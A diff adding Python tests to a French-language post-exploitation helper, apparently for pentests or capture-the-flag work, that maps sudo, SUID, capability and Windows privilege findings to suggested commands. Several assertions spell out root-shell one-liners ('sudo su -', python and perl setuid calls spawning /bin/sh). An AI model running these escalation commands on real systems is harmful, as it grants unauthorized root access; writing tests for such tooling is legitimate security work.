@@ -159,6 +159,61 @@ def test_pistes_maison_de_la_sonde():
     assert not any(t.endswith(("mount", " su", " x")) for t in cmd)
 
 
+def test_sudo_all_propose_un_shell_direct():
+    from chocoscan.postexploit import analyze_linux_priv
+    out = "uid=1000(bob)\n==SUDO==\n(ALL : ALL) NOPASSWD: ALL\n"
+    s = st()
+    s.privesc = {"ts": 1, "os": "linux", "raw": out, "findings": analyze_linux_priv(out)["findings"]}
+    cmd = {q["title"]: q["command"] for q in quests.build(s, [])["quests"] if q["line"] == "side"}
+    assert cmd["sudo NOPASSWD: ALL (ALL : ALL)"] == "sudo su -   # accès sudo complet (ALL) : shell root direct"
+
+
+def test_binaire_suid_ou_sudo_versionne_reste_reconnu():
+    """python3.11, pas juste python3 : sinon un vrai linpeas (qui donne toujours la version
+    exacte) ne proposait plus aucune commande pour le binaire le plus courant d'un GTFOBins."""
+    from chocoscan.postexploit import analyze_linux_priv
+    out = ("uid=1000(bob)\n==SUDO==\n(root) NOPASSWD: /usr/bin/python3.11\n"
+           "==SUID==\n/usr/bin/python3.10\n")
+    s = st()
+    s.privesc = {"ts": 1, "os": "linux", "raw": out, "findings": analyze_linux_priv(out)["findings"]}
+    cmd = {q["title"]: q["command"] for q in quests.build(s, [])["quests"] if q["line"] == "side"}
+    assert cmd["sudo NOPASSWD: python3.11 (root)"] == "sudo python3.11 -c 'import os;os.system(\"/bin/sh\")'"
+    assert cmd["SUID python3.10"] == "/usr/bin/python3.10 -c 'import os;os.setuid(0);os.system(\"/bin/sh\")'"
+
+
+def test_sudo_sur_un_script_precis_reste_prudent():
+    """Un argument figé après le binaire restreint sudoers à CE script : pas de one-liner
+    GTFOBins générique (qui tenterait d'invoquer l'interpréteur librement)."""
+    from chocoscan.postexploit import analyze_linux_priv
+    out = "uid=1000(bob)\n==SUDO==\n(root) NOPASSWD: /usr/bin/python3.11 /opt/x.py\n"
+    s = st()
+    s.privesc = {"ts": 1, "os": "linux", "raw": out, "findings": analyze_linux_priv(out)["findings"]}
+    cmd = {q["title"]: q["command"] for q in quests.build(s, [])["quests"] if q["line"] == "side"}
+    assert cmd["sudo NOPASSWD: python3.11 (root)"] == "ls -l /usr/bin/python3.11; cat /usr/bin/python3.11"
+
+
+def test_capability_setuid_colle_au_langage_du_binaire():
+    from chocoscan.postexploit import analyze_linux_priv
+    out = "uid=1000(bob)\n/usr/bin/perl cap_setuid=ep\n/usr/bin/python3.10 cap_setuid=ep\n"
+    s = st()
+    s.privesc = {"ts": 1, "os": "linux", "raw": out, "findings": analyze_linux_priv(out)["findings"]}
+    cmd = {q["title"]: q["command"] for q in quests.build(s, [])["quests"] if q["line"] == "side"}
+    assert "exec \"/bin/sh\"" in cmd["perl (cap_setuid)"] and "POSIX::setuid" in cmd["perl (cap_setuid)"]
+    assert cmd["python3.10 (cap_setuid)"] == "python3.10 -c 'import os;os.setuid(0);os.system(\"/bin/sh\")'"
+
+
+def test_sonde_windows_fait_apparaitre_des_quetes():
+    """analyze_windows_priv() range ses pistes dans privileges/checks, pas findings : sans
+    conversion, aucune quête secondaire n'apparaissait jamais pour une cible Windows."""
+    from chocoscan.postexploit import analyze_windows_priv, windows_findings
+    out = "SeImpersonatePrivilege  Impersonate a client  Enabled"
+    s = st()
+    analyzed = analyze_windows_priv(out)
+    s.privesc = {"ts": 1, "os": "windows", "raw": out, "findings": windows_findings(analyzed)}
+    titles = [q["title"] for q in quests.build(s, [])["quests"] if q["line"] == "side"]
+    assert "SeImpersonatePrivilege" in titles
+
+
 def test_le_mot_de_passe_ne_finit_pas_dans_l_identifiant_de_quete():
     s = st(creds=[Cred(id="c1", user="bob", secret="Winter2024!", kind="mot de passe")])
     q = next(q for q in quests.build(s, [])["quests"] if q["cat"] == "creds")
